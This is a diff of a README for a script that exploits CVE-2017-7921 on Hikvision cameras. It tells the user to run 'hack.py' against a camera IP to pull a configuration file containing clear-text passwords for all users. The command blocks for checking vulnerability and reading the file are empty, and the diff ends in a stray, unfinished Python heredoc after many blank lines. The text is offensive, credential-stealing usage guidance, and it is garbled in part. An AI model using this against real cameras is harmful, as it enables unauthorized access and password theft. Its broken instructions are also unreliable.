@@ -1,4 +1,43 @@
-# hikvision_backdoor_password CVE-2017-7921
+# hikvision_password_hack CVE-2017-7921
+Exploits the CVE-2017-7921 vulnerability. Only works on semi-old firmwares like mine. On older firmwares you can use [hikvision-keygen](https://github.com/nnsee/hikvision-keygen)
+
+## My device
+- Model:
+- Firmware version:
+
+## ¿Your device is vulnerable?
+Run on your browser search bar:
+```
+```
+## How to run the script
+On Linux or Windows (with WSL)
+```
+python3 hack.py <camera_ip>
+```
+For example:
+```
+python3 hack.py 192.168.0.14
+```
+Now you have a .bin file and has to be read with:
+```
+
+```
+Here you can find all the configuration, including the clear-text passwords for all users ;)
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
 python3 - <<'PY'
 from pathlib import Path
 
